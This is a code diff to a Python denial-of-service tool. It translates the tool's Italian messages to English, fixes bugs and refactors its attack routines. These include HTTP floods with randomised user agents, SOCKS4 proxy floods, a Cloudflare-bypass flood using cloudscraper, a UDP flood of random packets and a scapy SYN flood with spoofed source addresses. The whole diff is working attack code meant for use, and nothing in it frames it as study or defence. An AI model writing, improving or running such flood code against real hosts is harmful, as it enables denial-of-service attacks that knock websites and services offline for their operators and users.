@@ -28,7 +28,7 @@ def _import_third_party():
     import wget
     import cloudscraper
     import urllib3
-    from scapy.all import sr1, IP, TCP, ICMP
+    from scapy.all import sr1, IP, TCP, ICMP, send
     from fake_useragent import UserAgent
     from rich.console import Console
     from rich.markup import escape as _rich_escape
@@ -39,8 +39,7 @@ def _import_third_party():
 try:
     _import_third_party()
 except ImportError:
-    pip = "pip3" if sys.platform.startswith(("linux", "freebsd")) else "pip"
-    os.system(f"{pip} install {REQUIRED}")
+    os.system(f"{sys.executable} -m pip install {REQUIRED}")
     _import_third_party()
 
 urllib3.disable_warnings()
@@ -83,7 +82,7 @@ try:
     _ua = UserAgent()
 
     def get_useragent():
-        """UA reale e aggiornato da fake-useragent."""
+        """Real and up-to-date UA from fake-useragent."""
         return _ua.random
 
 except Exception:
@@ -212,7 +211,7 @@ def start_url():
             url = "http://" + url
 
     except:
-        print("[!] Hai sbagliato a scrivere, prova di nuovo [!]")
+        print("[!] You made a mistake while typing; try again.")
         start_url()
     logo()
     try:
@@ -220,7 +219,7 @@ def start_url():
     except:
         host_url = url.replace("http://", "").replace("https://", "").split("/")[0]
     if host_url in black_lists:
-       print("\n[X] ERROR: Sito In Backlits")
+       print("\n[X] ERROR: Site Blacklisted")
        sleep(4)
        url      = ""
        url_main = ""
@@ -237,10 +236,10 @@ def start_port():
     if port == '':
         if "https" in url:
                 port = int(443)
-                print("[!] Selected Port = 443 [!]")
+                print("[!] Selected Port = 443")
         else:
             port = int(80)
-            print("[!] Selected Port = 80 [!]")
+            print("[!] Selected Port = 80")
     else:
         port = int(port)
 
@@ -252,7 +251,7 @@ def proxies_list():
     elif sys.platform.startswith("freebsd"):
         pass
     else:
-        for file in glob("*.txt"):
+        for file in glob.glob("*.txt"):
             print("|_--> " + file)
     out_file = str(input("[+] " +str(filenam2)+ " [" +str(filenam1)+ ".txt]: "))
     if out_file == "":
@@ -329,7 +328,7 @@ def start_mode():
         logo()
         numthreads()
     else:
-        print ("[!] Hai sbagliato a digitare, prova di nuovo [!]\n")
+        print ("[!] You made a typing error; try again.\n")
         start_mode()
 
 error_cf = int(0)
@@ -349,7 +348,7 @@ def pass_cf():
         print("[!] ... [" + str(error_cf) + "] " + str(e))
         if error_cf > 5:
             os.system("cls" if os.name == "nt" else "clear")
-            print("[!] ERROR BYPASS\n[!] Seleziona altro o ignora il metodo")
+            print("[!] ERROR BYPASS\n[!] Select another or skip the method")
             start_mode()
         else:
             pass_cf()
@@ -362,13 +361,13 @@ def choice_method_attack():
     method_attack = input("[*] Choice Request [1/2]: ")
     if (method_attack == "1") or (method_attack == ""):
         name_method_attack = "Normal"
-        print("[!] Metodo scelto Attacco normale")
+        print("[!] Chosen method: Normal attack")
         method_attack = "1"
     elif method_attack == "2":
         name_method_attack = "Spam"
-        print("[!] Metodo scelto Attacco Spam")
+        print("[!] Chosen method: Spam attack")
     else:
-        print ("[!] Hai sbagliato a digitare, prova di nuovo [!]\n")
+        print ("[!] You made a typing error; try again.\n")
         choice_method_attack()
     logo()
     start_mode()
@@ -381,7 +380,7 @@ def choice_down_proxies():
         print("|_--> 1: Server X")
         print("|_--> 2: Server Z")
         sel_pr = input("[?] Server Get [1/2]: ")
-        if choice_mode == "proxy":
+        if choice_mode == "1":
             if sel_pr == "1":
                 urlproxy = "https://www.proxy-list.download/api/v1/get?type=http"
             else:
@@ -400,10 +399,10 @@ def choice_down_proxies():
 def numthreads():
 	global threads
 	try:
-		threads = int(input("Insert number of threads (3000): "))
+		threads = int(input("Insert number of threads (800): "))
 	except ValueError:
-		threads = 3000
-		print ("3000 threads selected.\n")
+		threads = 800
+		print ("800 threads selected.\n")
 	multiplication()
 
 def multiplication():
@@ -419,9 +418,9 @@ def numthreads():
     global threads
     try:
         print("-----------------------------")
-        threads = int(input("[*] Threads [3000]: "))
+        threads = int(input("[*] Threads [800]: "))
     except ValueError:
-        threads = int(3000)
+        threads = int(800)
         print ("[!] Selected Threads " +str(threads)+ " [!]\n")
     logo()
     begin()
@@ -431,7 +430,7 @@ def begin():
     if choice6 == "":
         #webbrowser.open("http...", new=0, autoraise=True)
         if ("edu" in url) or ("vn" in url) or ("hentai" in url) or ("porn" in url):
-            print("[+] Pronti all'attacco------>")
+            print("[+] Ready to attack------>")
             sleep(3)
         attack()
         print()
@@ -477,44 +476,48 @@ class raw_dos(threading.Thread):
     def __init__(self, counter):
         threading.Thread.__init__(self)
         self.counter = counter
+
     def run(self):
         global req_code, error
-        headersx={"Host" : str(host_url),
-        "Connection" : "keep-alive",
-        "Cache-Control" : "max-age=0",
-        "Upgrade-Insecure-Requests" : "1",
-        "UserAgent" : get_useragent(),
-        "Accept" : "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3",
-        "Accept-Encoding" : "gzip, deflate",
-        "Accept-Language" : "vi,en;q=0.9,en-US;q=0.8"}
+        headersx = {
+            "Host": str(host_url),
+            "Connection": "keep-alive",
+            "Cache-Control": "max-age=0",
+            "Upgrade-Insecure-Requests": "1",
+            "User-Agent": get_useragent(),
+            "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3",
+            "Accept-Encoding": "gzip, deflate",
+            "Accept-Language": "vi,en;q=0.9,en-US;q=0.8"
+        }
+
         if method_attack == "1":
             requests.get(url, headers=headersx)
         else:
-            requests.get(url+ "/?=" +str(random.randint(0,20000)), headers=headersx)
+            requests.get(url + "/?=" + str(random.randint(0, 20000)), headers=headersx)
+
         while True:
             try:
                 if method_attack == "1":
                     requests.get(url, headers=headersx)
+                    req_code += 1  # Incrementa il contatore delle richieste
+                    sys.stdout.write("[WARN] RAW Flood | [" + host_url + ":" + str(port) + "] | Sent [" + str(req_code) + "] | Error: [" + str(error) + "]\r")
+                    sys.stdout.flush()
                 else:
-                    requests.get(url+ "/?=" +str(random.randint(0,20000)), headers=headersx)
-                print("[+] attacco DDos| Raw-DoS @ " +str(random.randint(0, 1000))+ " => " +str(host_url)+ ":" +str(port))
-                while True:
-                    try:
-                        for _ in range(100):
-                            if method_attack == "1":
-                                requests.get(url, headers=headersx)
-                            else:
-                                requests.get(url+ "/?=" +str(random.randint(0,20000)), headers=headersx)
-                    except:
-                        try:
-                            pass
-                        except:
-                            pass
-            except:
-                try:
-                    pass
-                except:
-                    pass
+                    requests.get(url + "/?=" + str(random.randint(0, 20000)), headers=headersx)
+                
+                print("[WARN] flooding | Raw-DoS @ " + str(random.randint(0, 1000)) + " => " + str(host_url) + ":" + str(port))
+
+                for _ in range(100):
+                    if method_attack == "1":
+                        requests.get(url, headers=headersx)
+                    else:
+                        requests.get(url + "/?=" + str(random.randint(0, 20000)), headers=headersx)
+                    req_code += 1  # Incrementa il contatore delle richieste
+                    sys.stdout.write("[WARN] RAW Flood | [" + host_url + ":" + str(port) + "] | Sent [" + str(req_code) + "] | Error: [" + str(error) + "]\r")
+                    sys.stdout.flush()
+
+            except Exception as e:
+                error += 1
 
 class Proxy(threading.Thread):
 
@@ -661,7 +664,7 @@ class Socks(threading.Thread):
                     if str(port) == '443':
                         s = ssl.wrap_socket(s)
                     s.send(str.encode(request))
-                    print(" DDos attacco| Socks4 @ " +str(proxy[0])+ " => [" +host_url+ ":" +str(port)+ "]")
+                    print(" flooding | Socks4 @ " +str(proxy[0])+ " => [" +host_url+ ":" +str(port)+ "]")
                     try:
                         for y in range(multiple):
                             s.send(str.encode(request))
@@ -709,9 +712,9 @@ class Home(threading.Thread):
                 s.send(str.encode(request))
                 s.send(str.encode(request))
                 s.send(str.encode(request))
-                print("[+] DDos attacco | Home @ " +str(random.randint(0, 1000))+ " => " +str(host_url)+ ":" +str(port))
+                print("[WARN] flooding | Home @ " +str(random.randint(0, 1000))+ " => " +str(host_url)+ ":" +str(port))
                 req_code += 1
-                sys.stdout.write("[!] DDos attacco | Sent [" +str(req_code)+ "] | Error [" +str(error)+ "]|=> [" +host_url+ ":" +str(port)+ "]\r")
+                sys.stdout.write("[WARN] flooding | Sent [" +str(req_code)+ "] | Error [" +str(error)+ "]|=> [" +host_url+ ":" +str(port)+ "]\r")
                 sys.stdout.flush()
                 try:
                     for y in range(multiple):
@@ -763,7 +766,7 @@ class JSv1(threading.Thread):
                     http.request("GET", url, headers=headersx)
                 else:
                     http.request("GET /?=" +str(random.randint(0,20000)), headers=headersx)
-                print("[+] DDos attacco | JS-Normal @ " +str(random.randint(0, 1000))+ " => " +str(host_url))
+                print("[WARN] flooding | JS-Normal @ " +str(random.randint(0, 1000))+ " => " +str(host_url))
                 try:
                     for y in range(multiple):
                         http.request("GET", url,headers=headersx)
@@ -784,7 +787,7 @@ class JSv2(threading.Thread):
     def __init__(self, counter):
         threading.Thread.__init__(self)
         self.counter = counter
-        self.scraper = cloudscraper.create_scraper()  # Utilizza cloudscraper per gestire la protezione di Cloudflare
+        self.scraper = cloudscraper.create_scraper()
 
     def run(self):
         global req_code, error
@@ -793,9 +796,9 @@ class JSv2(threading.Thread):
                 if method_attack == "1":
                     soso = self.scraper.get(url, timeout=15)
                 else:
-                    soso = self.scraper.get(url + "?=" + str(random.randint(0, 20000)), timeout=15)
+                    soso = self.scraper.get(url + "&=" + "?=" + str(random.randint(0, 20000)), timeout=15)
                 
-                print(f"[+] DDos attacco | JS-Normal @ {random.randint(0, 1000)} => {host_url}")
+                print(f"[WARN] flooding | JS-Normal @ {random.randint(0, 1000)} => {host_url}")
                 req_code += 1
                 
                 for _ in range(multiple):
@@ -803,44 +806,35 @@ class JSv2(threading.Thread):
                     if method_attack == "1":
                         soso = self.scraper.get(url, timeout=15)
                     else:
-                        soso = self.scraper.get(url + "?=" + str(random.randint(0, 20000)), timeout=15)
+                        soso = self.scraper.get(url + "&=" + "?=" + str(random.randint(0, 20000)), timeout=15)
                     
             except Exception as e:
-                print(f"Error: {e}")  # Stampa l'errore per il debug
+                print(f"Error: {e}")
                 error += 1
 
-    def udpflood():
-        global req_code, error
-        tar = (str(host_ip), int(port))
-        bytes = random._urandom(1180)  # 1475
+def udpflood():
+    global req_code, error
+    tar = (str(host_ip), int(port))
+    data = random._urandom(1180)
 
-        while True:
-            s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-            try:
+    while True:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        try:
+            req_code += 1
+            s.sendto(data, tar)
+            sys.stdout.write("[+] UDP Flood | [" + host_url + ":" + str(port) + "] | Sent [" + str(req_code) + "] | Error: [" + str(error) + "]\r")
+            sys.stdout.flush()
+
+            for y in range(multiple):
+                s.sendto(data, tar)
                 req_code += 1
-                s.sendto(bytes, tar)
                 sys.stdout.write("[+] UDP Flood | [" + host_url + ":" + str(port) + "] | Sent [" + str(req_code) + "] | Error: [" + str(error) + "]\r")
                 sys.stdout.flush()
 
-                for y in range(multiple):
-                    s.sendto(bytes, tar)
-                    req_code += 1
-                    sys.stdout.write("[+] UDP Flood | [" + host_url + ":" + str(port) + "] | Sent [" + str(req_code) + "] | Error: [" + str(error) + "]\r")
-                    sys.stdout.flush()
-
-            except Exception:
-                try:
-                    s.close()
-                    error += 1
-                except:
-                    pass
-
-            finally:
-                try:
-                    s.close()
-                    error += 1
-                except:
-                    pass
+        except Exception:
+            error += 1  # Incrementa il contatore degli errori
+        finally:
+            s.close()
 
 class synflood(threading.Thread):
     def __init__(self, counter):
@@ -856,7 +850,7 @@ class synflood(threading.Thread):
         
             IP_Packet = IP ()
             IP_Packet.src = ".".join(map(str, (randint(0,255)for _ in range(4))))
-            IP_Packet.dst = host_url
+            IP_Packet.dst = host_ip
         
             TCP_Packet = TCP ()
             TCP_Packet.sport = s_port
